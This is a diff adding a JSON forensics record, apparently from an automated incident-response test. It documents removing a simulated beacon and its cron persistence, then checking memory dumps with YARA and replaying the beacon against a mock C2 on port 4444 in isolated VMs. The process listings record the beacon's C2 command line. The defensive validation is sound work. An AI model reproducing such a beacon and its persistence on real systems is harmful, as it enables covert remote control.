+        "payload_hash": "1ea2c53c2e186bcb5c2db3d48b0e1c6b0fea4dfbca14b0419c72fd74c90b7aa6",
+        "seq": 8
+      },
+      "original_checks": {
+        "api_unchanged": true,
+        "beacon_bin_sha256_after": "fcd55dbed13ded90cd92d7145471076013b10c70a3f1bc823722f9ab6030d976",
+        "beacon_bin_sha256_before": "fcd55dbed13ded90cd92d7145471076013b10c70a3f1bc823722f9ab6030d976",
+        "c2_hits_during": 52,
+        "c2_still_answering": true,
+        "cron_sha256_after": "c5cc2d3cb172970dbc847606a29b01c338b5decfc0110287a3a35f1d8f6b8d49",
+        "cron_sha256_before": "c5cc2d3cb172970dbc847606a29b01c338b5decfc0110287a3a35f1d8f6b8d49",
+        "hashes_unchanged": true,
+        "http_after": "200",
+        "http_before": "200",
+        "http_ok": true,
+        "machine_id": "mch_e3a0cc122a204b0d4f2f",
+        "machine_ip": "10.64.0.3",
+        "pid_after": "13433",
+        "pid_before": "13433",
+        "pid_unchanged": true,
+        "untouched": true
+      },
+      "original_untouched": true,
+      "pass": true,
+      "patch_description": "zero file blocks of /opt/beacon/beacon, /tmp/beacon, /var/log/twin-beacon.log, /tmp/persistence.sh; stop beacon; zero free memory (MemAvailable - 160 MiB); remove the files + /etc/cron.d/twin-beacon; drop_caches",
+      "patch_diff_sha256": "996fb589f2bdf63aa75b66c022db16ff2f69114a38a01dafbf3924347b63c8f4",
+      "patch_output": "zeroed_bytes=1477959680\nafter_patch_beacon=\nafter_patch_bin=no\nafter_patch_cron=no\nafter_patch_journal_marker=0\nafter_patch_app=200",
+      "point_id": "pnt_b60c4e279762ed95c322",
+      "probe_differential_ok": true,
+      "probe_output_sha256": "c4e9ab5e6af3c60aa575f41686ed7fd56d909a38a0df3d9ceb47108d1a51c24b",
+      "probe_patched_fails": true,
+      "probe_patched_raw": "pid=none bin=no cron=no app=200",
+      "probe_patched_result": "beacon_absent_app_200",
+      "probe_script": "b=$(pgrep -x beacon | head -1); f=no; [ -f /opt/beacon/beacon ] && f=yes; c=no; [ -f /etc/cron.d/twin-beacon ] && c=yes; app=$(curl -s -m 3 -o /dev/null -w \"%{http_code}\" http://127.0.0.1:8080/login.php 2>/dev/null || echo 000); echo \"pid=${b:-none} bin=$f cron=$c app=$app\"",
+      "probe_unpatched_passes": true,
+      "probe_unpatched_raw": "pid=13433 bin=yes cron=yes app=200",
+      "probe_unpatched_result": "beacon_present_app_200",
+      "proof_fork_id": "mch_89961798b9a48b0ec52c",
+      "proof_fork_ip": "10.64.0.5",
+      "proof_fork_ms": 245,
+      "remediated_point_id": "pnt_c1b7b4f8f53f80223616",
+      "rollback_check": "unpatched twin forked from the retained pre-fix point reproduces the finding (beacon present, app 200)",
+      "rollback_ok": true,
+      "unpatched_fork_id": "mch_bc4c516109dd67962672",
+      "unpatched_fork_ip": "10.64.0.6",
+      "unpatched_fork_ms": 121,
+      "yara_proof": {
+        "boot_kind": "cold",
+        "cold_boot": {
+          "avml_sha256": "13637086a1f93aa105be21f4ebf77936744bf4808d78469e075b644389d169f0",
+          "avml_version": "avml 0.22.0",
+          "avml_wall_ms": 31606,
+          "boot_id": "5734ce0e-6ba7-4356-b7ab-9d06797cebf4",
+          "boot_id_before": "37df296e-d4da-4b80-a2ea-e15d04a9242d",
+          "boot_id_changed": true,
+          "boot_id_changed_note": "supporting evidence only: a warm reboot also changes boot_id; the gate is the point-free cold create, marker absence and clean dumps",
+          "cmdline": "BOOT_IMAGE=/boot/vmlinuz-6.12.122+deb13-cloud-amd64 root=PARTUUID=fa6159d0-1def-4585-9286-ac4187b0fdcd ro console=tty0 console=ttyS0,115200 earlyprintk=ttyS0,115200 consoleblank=0 no5lvl",
+          "copyout_ms": 6514,
+          "create_ms": 101,
+          "create_request": [
+            "machine",
+            "create",
+            "dsk_0f3928a3401dd73d5114",
+            "--name",
+            "twin-cold-1798646957",
+            "--kind",
+            "efi",
+            "--cpus",
+            "2",
+            "--memory",
+            "2048M",
+            "--block",
+            "seed=dsk_9cc7c80fe6e92cc95ffd",
+            "--net",
+            "eth0=net_a44d0c97ff1ad7ec4c3d",
+            "--egress",
+            "eth0=none",
+            "--wait",
+            "--json"
+          ],
+          "created_with_point": false,
+          "disk_copy_ms": 16,
+          "dump_path": "/home/boxd/cases/v127-inc-1/evidence/remediation/proof-cold.lime",
+          "dump_sha256": "eadc524fbf06f00dbba067396624927af71d8d4797fbeaf1be549c698f3d7347",
+          "dump_size_bytes": 1086371904,
+          "egress": "eth0=none",
+          "fork_id": "mch_46897e8721a2ecb152f8",
+          "fork_ip": "10.64.0.7",
+          "guest_ready_ms": 11512,
+          "hash_match": true,
+          "kernel_release": "6.12.122+deb13-cloud-amd64",
+          "marker_occurrences": 0,
+          "marker_prefix_occurrences": 0,
+          "marker_zero": true,
+          "network_fresh": true,
+          "network_id": "net_a44d0c97ff1ad7ec4c3d",
+          "network_members": 1,
+          "network_name": "twin-cold-iso-1798646957",
+          "probe": "pid=none bin=no cron=no app=200",
+          "probe_matches_patched_expect": true,
+          "probe_ms": 1555,
+          "pslist_beacon_rows": 0,
+          "pslist_rows": 107,
+          "public_ports": 0,
+          "sha256_in_guest": "eadc524fbf06f00dbba067396624927af71d8d4797fbeaf1be549c698f3d7347",
+          "source_boot_disk_id": "dsk_110d7125b02f7cb0c52b",
+          "source_boot_disk_size_bytes": 6442450944,
+          "source_disks": [
+            {
+              "disk_id": "dsk_110d7125b02f7cb0c52b",
+              "name": "boot",
+              "size_bytes": 6442450944
+            },
+            {
+              "disk_id": "dsk_7a03ea92ea8e22f3972d",
+              "name": "seed",
+              "size_bytes": 374784
+            }
+          ],
+          "yara": {
+            "binary": "/home/boxd/bin/yara",
+            "binary_sha256": "ddb0887c8c5904b59d31f2d0ac4e3b758d4b54d3903527427b6cf64d2ecfa704",
+            "output_bytes": 0,
+            "output_file": "proof-cold.yara.txt",
+            "output_sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+            "rule_hits": 0,
+            "rules_sha256": "76aa63d9cffaaf09781155c37142808b3a10006d69b3d828850dcaef36f8e8d0",
+            "string_hits": 0,
+            "version": "4.6.0",
+            "wall_ms": 1266
+          },
+          "yara_clean": true,
+          "yara_x": {
+            "binary": "/home/boxd/bin/yr",
+            "binary_sha256": "5f50312c9f838956eff6c394fdcc6b684c9f4c50718e8086baccbb79871644f3",
+            "max_rss_kb": 1081760,
+            "output_bytes": 43,
+            "output_file": "proof-cold.yara_x.json",
+            "output_sha256": "c9f69d25de676b6d5324fc0c877e8425111ed670222d0b8c3ec5ed99aa971860",
+            "rc": 0,
+            "rule_hits": 0,
+            "rules_matched": [],
+            "rules_sha256": "76aa63d9cffaaf09781155c37142808b3a10006d69b3d828850dcaef36f8e8d0",
+            "string_hits": 0,
+            "version": "1.25.0",
+            "wall_ms": 144
+          },
+          "yara_x_clean": true
+        },
+        "marker": {
+          "fix_boot_id": "37df296e-d4da-4b80-a2ea-e15d04a9242d",
+          "fix_memory": {
+            "env_count": 1,
+            "env_ok": true,
+            "file_ok": true,
+            "present_in_fix_memory": true,
+            "shm_type": "tmpfs"
+          },
+          "fix_stopped": true,
+          "occurrences_in_cold_dump": 0,
+          "prefix_occurrences_in_cold_dump": 0,
+          "present_in_fix_memory": true,
+          "stop_ms": 4458,
+          "token_sha256": "10c6d5be295432e8293678a9db463ab442e3d595ff738f968d82433d1f9d787e",
+          "zero_in_cold_dump": true
+        },
+        "marker_zero": true,
+        "memory_backing": "fresh_anonymous",
+        "note": "Cold boot is the clean-memory pass gate: the patched disk is booted as a fresh machine with no --point on a fresh network (eth0=none), so virtax backs guest RAM with fresh anonymous zero-filled pages; the dump must show 0 YARA 4.6.0 hits, 0 YARA-X 1.25.0 hits, 0 Vol3 beacon processes and 0 occurrences of a random marker planted only in the stopped fix fork's memory. Provenance fields (created_with_point, boot_kind, memory_backing, egress) are derived from the recorded vx machine create request; boot_id_changed is supporting evidence only. Warm reboot is an opt-in diagnostic (warm_reboot_diagnostic), never a pass gate.",
+        "point_id": null,
+        "pre_fix": {
+          "dump_sha256": "a996a63b3bd9133d5c116e44408c3900c6eb592cdb0c13b81d6f444eb85aa7f3",
+          "yara_rule_hits": 1,
+          "yara_string_hits": 70
+        },
+        "proof_ok": true,
+        "rules": "scenario/rules/twin_beacon.yar",
+        "rules_sha256": "76aa63d9cffaaf09781155c37142808b3a10006d69b3d828850dcaef36f8e8d0",
+        "warm_reboot_diagnostic": null,
+        "yara_clean_cold": true
+      },
+      "yara_proof_ok": true,
+      "yara_proof_requested": true
+    },
+    "replay": {
+      "attempt_log_sha256": "748dc2bfb64aeecf2760f00b0d85d628d3d2f8b212ef4ac6bb58b972ac94ef42",
+      "c2_ip": "10.64.0.2",
+      "c2_machine_id": "mch_c84436e81fc27930777d",
+      "c2_port": 4444,
+      "conntrack_handled": "sudo -n conntrack -F per run (table emptied=true, exit 0: conntrack v1.4.8 (conntrack-tools): connection tracking table has been emptied.; conntrack-tools 1.4.8 on kernel 6.18 prints 'invalid parameters' after emptying the table; host nf_conntrack does not show guest→guest 10.64.0.x traffic on this cluster, so the flush is belt-and-braces)",
+      "conntrack_method": "flush",
+      "conntrack_rcs": [
+        0
+      ],
+      "control_network": "p1-open",
+      "differential": true,
+      "differential_ok": true,
+      "differential_runs": "1/1",
+      "egress_rules": {
+        "r1": "eth0=none",
+        "r1b": "eth0=none",
+        "r2": "eth0=all"
+      },
+      "event_anchor": {
+        "events_seen": 31,
+        "first_at": 220,
+        "last_at": 268,
+        "last_what": "disk-removed",
+        "source": "vx cluster events --json"
+      },
+      "guest_transport": "auto",
+      "ledger": {
+        "entry_hash": "cf7fe70432ea964027f78bec12727c913fc02714ca7e5d85bca12f99fbee49e6",
+        "kind": "replay",
+        "payload_hash": "987a4a15833869048a0a190b31cae01e7b38d419c0c006fad36d85a740a137ee",
+        "seq": 6
+      },
+      "machines_left": 2,
+      "networks": {
+        "r1": "fresh isolated network per run (twin-iso-r<run>-<ts>)",
+        "r1b": "p1-open",
+        "r2": "p1-open"
+      },
+      "of_machine": "mch_e3a0cc122a204b0d4f2f",
+      "point_id": "pnt_b60c4e279762ed95c322",
+      "r1_answered": [
+        0
+      ],
+      "r1_attempts": [
+        2
+      ],
+      "r1_attempts_blocked": 2,
+      "r1_total_answered": 0,
+      "r1_total_attempts": 2,
+      "r1_twin_ids": [
+        "mch_b56875d6274e9cbfc929"
+      ],
+      "r1b_answered": [
+        7
+      ],
+      "r1b_attempts": [
+        5
+      ],
+      "r1b_same_network_reached": true,
+      "r1b_total_answered": 7,
+      "r1b_total_attempts": 5,
+      "r1b_twin_ids": [
+        "mch_268535580b5eba6827a4"
+      ],
+      "r2_answered": [
+        8
+      ],
+      "r2_attempts": [
+        6
+      ],
+      "r2_attempts_answered": 8,
+      "r2_total_answered": 8,
+      "r2_total_attempts": 6,
+      "r2_twin_ids": [
+        "mch_f7a6115efb890e82aaba"
+      ],
+      "run_errors": [],
+      "runs": 1,
+      "runs_detail": [
+        {
+          "branches": [
+            {
+              "active_opens_t0": 27,
+              "active_opens_t1": 29,
+              "answered": 0,
+              "attempts": 2,
+              "beacon_alive": true,
+              "branch": "r1",
+              "disk_copy_ms": 12,
+              "egress": "eth0=none",
+              "fork_ms": 134,
+              "guest_ready_ms": 1491,
+              "ip": "10.64.0.4",
+              "name": "twin-r1-1-1798646920",
+              "network_fresh": true,
+              "network_id": "net_b8d069d3248f2d5b9049",
+              "network_members": 1,
+              "network_name": "twin-iso-r1-1798646920",
+              "ps_beacon": "13433 beacon          /opt/beacon/beacon --host 10.64.0.2 --port 4444 --loop --delay 2 --log /var/log/twin-beacon.log;",
+              "public_ports": 0,
+              "sent_delta": 0,
+              "ss_4444": "TIME-WAIT 0      0          10.64.0.3:42574      10.64.0.2:4444 ;TIME-WAIT 0      0          10.64.0.3:42560      10.64.0.2:4444 ;",
+              "transport": "ssh",
+              "twin_id": "mch_b56875d6274e9cbfc929",
+              "worker": "worker-0"
+            },
+            {
+              "active_opens_t0": 27,
+              "active_opens_t1": 33,
+              "answered": 8,
+              "attempts": 6,
+              "beacon_alive": true,
+              "branch": "r2",
+              "disk_copy_ms": 17,
+              "egress": "eth0=all",
+              "fork_ms": 150,
+              "guest_ready_ms": 1419,
+              "ip": "10.64.0.5",
+              "name": "twin-r2-1-1798646920",
+              "network_fresh": false,
+              "network_id": "net_3cfa2659657edaad93fb",
+              "network_members": 3,
+              "network_name": "p1-open",
+              "ps_beacon": "13433 beacon          /opt/beacon/beacon --host 10.64.0.2 --port 4444 --loop --delay 2 --log /var/log/twin-beacon.log;",
+              "public_ports": 0,
+              "sent_delta": 6,
+              "ss_4444": "TIME-WAIT 0      0          10.64.0.3:42574      10.64.0.2:4444 ;TIME-WAIT 0      0          10.64.0.3:42560      10.64.0.2:4444 ;",
+              "transport": "ssh",
+              "twin_id": "mch_f7a6115efb890e82aaba",
+              "worker": "worker-0"
+            },
+            {
+              "active_opens_t0": 27,
+              "active_opens_t1": 32,
+              "answered": 7,
+              "attempts": 5,
+              "beacon_alive": true,
+              "branch": "r1b",
+              "disk_copy_ms": 18,
+              "egress": "eth0=none",
+              "fork_ms": 116,
+              "guest_ready_ms": 1463,
+              "ip": "10.64.0.6",
+              "name": "twin-r1b-1-1798646920",
+              "network_fresh": false,
+              "network_id": "net_3cfa2659657edaad93fb",
+              "network_members": 4,
+              "network_name": "p1-open",
+              "ps_beacon": "13433 beacon          /opt/beacon/beacon --host 10.64.0.2 --port 4444 --loop --delay 2 --log /var/log/twin-beacon.log;",
+              "public_ports": 0,
+              "sent_delta": 5,
+              "ss_4444": "TIME-WAIT 0      0          10.64.0.6:32818      10.64.0.2:4444 ;TIME-WAIT 0      0          10.64.0.3:42574      10.64.0.2:4444 ;TIME-WAIT 0      0          10.64.0.3:42560      10.64.0.2:4444 ;",
+              "transport": "ssh",
+              "twin_id": "mch_268535580b5eba6827a4",
+              "worker": "worker-0"
+            }
+          ],
+          "conntrack_rc": 0,
+          "differential_ok": true,
+          "point_id": "pnt_b60c4e279762ed95c322",
+          "run": 1,
+          "run_start_utc": "2026-12-30T16:08:40Z",
+          "window_seconds": 10
+        }
+      ],
+      "runs_ok": 1,
+      "scope_note": "R1 is isolated because it is on a fresh network with egress none; R1b on the mock-C2 network with egress none still reaches the mock C2 — egress rules are outbound-internet only, a separate network is the isolation",
+      "static_evidence": {
+        "analysis_path": "efi-stock",
+        "analyst_machine_id": "twin-b",
+        "banner_match": true,
+        "bash_rows": 8,
+        "dump_sha256": "a996a63b3bd9133d5c116e44408c3900c6eb592cdb0c13b81d6f444eb85aa7f3",
+        "dump_size_bytes": 2143334496,
+        "ground_truth_match": true,
+        "isf_sha256": "dff0c8ea8c075b4502d333caa4f2687e3250f7c83ec25c32c00bfefc730670b3",
+        "malfind_rows": 0,
+        "peak_rss_kb": 2114148,
+        "pslist_rows": 109,
+        "rules_sha256": "76aa63d9cffaaf09781155c37142808b3a10006d69b3d828850dcaef36f8e8d0",
+        "sockstat_rows": 233,
+        "volatility_version": "2.28.2",
+        "wall_ms": 74540,
+        "yara_rule_hits": 1,
+        "yara_rules_matched": [
+          "Twin_Benign_Beacon_Strings"
+        ],
+        "yara_string_hits": 70
+      },
+      "static_evidence_note": "YARA/Vol3 findings come from the acquisition dump analysed in this case (state.last_analysis); the replay branches themselves are live behavioural probes",
+      "window_seconds": 10
+    }
+  }
+}
